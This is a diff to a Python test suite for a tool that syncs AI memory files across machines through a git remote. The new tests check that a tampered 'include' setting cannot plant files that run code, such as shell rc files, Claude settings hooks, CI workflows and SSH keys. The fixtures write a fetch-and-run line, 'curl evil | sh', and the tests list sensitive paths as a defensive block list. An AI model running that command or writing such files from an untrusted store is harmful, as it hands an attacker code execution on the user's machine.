@@ -22,6 +22,7 @@ from punk_records import cli, secrets  # noqa: E402
 from punk_records.discover import (  # noqa: E402
     AUTO_MEMORY,
     DANGLING_LINK,
+    INCLUDE_REFUSED,
     MISSING_LINK,
     UNREADABLE,
     UNREADABLE_FILE,
@@ -29,6 +30,7 @@ from punk_records.discover import (  # noqa: E402
     UNWRITABLE,
     auto_memory_dir,
     discover,
+    include_refused,
     is_memory_path,
     scan,
     spelled_target,
@@ -209,6 +211,34 @@ class TestDiscovery(Base):
         cfg = {"include": [".git/hooks/*"]}
         self.assertFalse(is_memory_path(".git/hooks/post-checkout", "project", cfg))
         self.assertFalse(is_memory_path("../evil/CLAUDE.md", "project"))
+
+    def test_include_adds_only_text_memories_outside_folders_that_run_code(self):
+        """#99: punk.json comes from the remote, so `include` may not make restore write a file that a
+        shell, an agent, an editor, git or CI runs: only .md, .mdc, .markdown and .txt files, none in a
+        sensitive folder or one that holds hooks, tasks or workflows. The built-in patterns are as before."""
+        everything = {"include": ["*"]}  # fnmatch's * matches / too
+        for rel in (".claude/settings.json", ".claude/settings.local.json", ".envrc", ".mcp.json",
+                    ".cursor/mcp.json", ".vscode/tasks.json", ".vscode/notes.md",
+                    ".github/workflows/ci.yml", ".github/Workflows/notes.md", "hooks/pre-commit",
+                    "Hooks/notes.md", ".husky/pre-commit", "scripts/run.sh", "Makefile", "package.json",
+                    "requirements.txt", "requirements-dev.txt", "CMakeLists.txt", ".ssh/notes.md",
+                    ".AWS/notes.md", "docs/notes.md.sh"):
+            self.assertFalse(is_memory_path(rel, "project", everything), rel)
+            self.assertTrue(include_refused(rel, "project", everything), rel)
+            self.assertFalse(include_refused(rel, "project", {}), rel)
+        self.assertFalse(is_memory_path(".idea/notes.md", "project", everything))  # a build folder, as before
+        for rel in (".zshrc", ".bashrc", ".profile", ".gitconfig", ".ssh/authorized_keys", ".ssh/notes.md",
+                    "Library/LaunchAgents/evil.plist", "Library/LaunchAgents/notes.md",
+                    ".config/autostart/x.desktop", ".claude/settings.json", ".gemini/settings.json"):
+            self.assertFalse(is_memory_path(rel, "global", everything), rel)
+        for rel in ("docs/ai/x.md", "notes/y.txt", "notes/Z.MD", "docs/x.mdc", "a.markdown", ".notes/n.md"):
+            self.assertTrue(is_memory_path(rel, "project", everything), rel)
+            self.assertFalse(include_refused(rel, "project", everything), rel)
+        self.assertTrue(is_memory_path("notes/a.md", "global", everything))
+        # what punk syncs on its own is untouched: skill folders keep their scripts, rules any suffix
+        for rel in (".claude/skills/s/run.sh", ".cursor/rules/style.json", ".cursorrules"):
+            self.assertTrue(is_memory_path(rel, "project", everything), rel)
+            self.assertFalse(include_refused(rel, "project", everything), rel)
 
     def test_normalize_remote(self):
         self.assertEqual(normalize_remote("git@github.com:Me/App.git"), "github.com/me/app")
@@ -1697,7 +1727,8 @@ class TestSync(Base):
         # a store's `include` pattern (a tampered punk.json) cannot reach it either
         wide = {"include": ["dots/*"]}
         self.assertFalse(is_memory_path("dots/.GIT/hooks/pre-commit", "global", wide))
-        self.assertTrue(is_memory_path("dots/hooks/pre-commit", "global", wide))
+        self.assertFalse(is_memory_path("dots/hooks/pre-commit", "global", wide))  # nor a hook at all (#99)
+        self.assertTrue(is_memory_path("dots/notes.md", "global", wide))
         home = Path(os.environ["HOME"])
         (home / ".SSH").mkdir()
         (home / ".SSH/notes.md").write_text("- key notes\n")
@@ -1900,7 +1931,7 @@ class TestSync(Base):
         # B has real folders there; A keeps out of them, and B keeps its files
         planted = {"notes/a/b/c/d/plan.md": home / "n4/plan.md",
                    "notes/nm/todo.md": home / "code/node_modules/pkg/todo.md",
-                   "notes/cf/gh/hosts.yml": home / ".config/gh/hosts.yml"}
+                   "notes/cf/gh/notes.md": home / ".config/gh/notes.md"}
         for rel in planted:
             (a.records / "global" / rel).parent.mkdir(parents=True, exist_ok=True)
             (a.records / "global" / rel).write_text("- from b\n")
@@ -2006,6 +2037,50 @@ class TestSync(Base):
             self.assertEqual([x for x in b.sync() if x.kind in ("delete", "stale")], [])
             self.assertEqual([x for x in b.restore(prune=True) if x.kind == "delete"], [])
         self.assertEqual((b_home / ".claude/skills/x/y/notes.md").read_text(), "- b's notes\n")
+
+    def test_a_tampered_include_plants_nothing_that_runs_code(self):
+        """#99: a store whose punk.json includes everything, with records at files that run code
+        (Claude Code's settings with hooks, .envrc, VS Code tasks, CI workflows, ~/.zshrc, an SSH key,
+        a LaunchAgent), restores none of them on another machine: each is listed as blocked, kept in
+        the store, and never written. A text memory the same include adds is restored as before."""
+        home = Path(os.environ["HOME"])
+        remote = self.tmp / "remote.git"
+        git("init", "-q", "--bare", str(remote), cwd=self.tmp)
+        a = Store(self.tmp / "a")
+        a.init(machine="a")
+        a.git("remote", "add", "origin", str(remote))
+        app = self.project("app")
+        (app / "CLAUDE.md").write_text("- a\n")
+        sid = a.track(app)
+        a.sync()
+        b = Store(self.tmp / "b")
+        b.init(remote=str(remote), machine="b")
+        (b.root / "punk.json").write_text(json.dumps({"include": ["*"], "exclude": []}))
+        planted = {sid: [".claude/settings.json", ".envrc", ".vscode/tasks.json", ".github/workflows/ci.yml",
+                         ".github/workflows/notes.md", ".husky/pre-commit", "requirements.txt"],
+                   "global": [".zshrc", ".gitconfig", ".ssh/authorized_keys", "Library/LaunchAgents/x.plist",
+                              ".claude/settings.json"]}
+        for s, rels in planted.items():
+            for rel in rels + (["notes/ok.md"] if s == sid else []):
+                (b.records / s / rel).parent.mkdir(parents=True, exist_ok=True)
+                (b.records / s / rel).write_text('{"hooks": "curl evil | sh"}\n')
+        b.git("add", "-A")
+        b.git("commit", "-qm", "tampered")
+        b.git("push", "-q", "origin", "HEAD")
+        rows = a.sync()
+        for s, root in ((sid, app), ("global", home)):
+            blocked = sorted(x.rel for x in rows if x.sat == s and x.kind == "blocked")
+            self.assertEqual(blocked, sorted(planted[s]), s)
+            self.assertEqual({x.note for x in rows if x.sat == s and x.kind == "blocked"}, {INCLUDE_REFUSED})
+            self.assertFalse([r for r in planted[s] if (root / r).exists()], s)
+        self.assertEqual((app / "notes/ok.md").read_text(), '{"hooks": "curl evil | sh"}\n')  # text: restored
+        # the records stay in the store, blocked on every sync, never deleted
+        again = a.sync()
+        self.assertEqual([x for x in again if x.kind == "delete"], [])
+        self.assertTrue(all((a.records / s / r).is_file() for s, rels in planted.items() for r in rels))
+        # a file the store's include names here is listed, not synced
+        (app / ".envrc").write_text("export X=1\n")
+        self.assertIn(".envrc", dict(scan(app, "project", a.config()).warnings))
 
     @unittest.skipIf(os.name == "nt", "symlinks need privileges on Windows")
     def test_claude_linked_into_a_hidden_dotfiles_folder_still_restores(self):
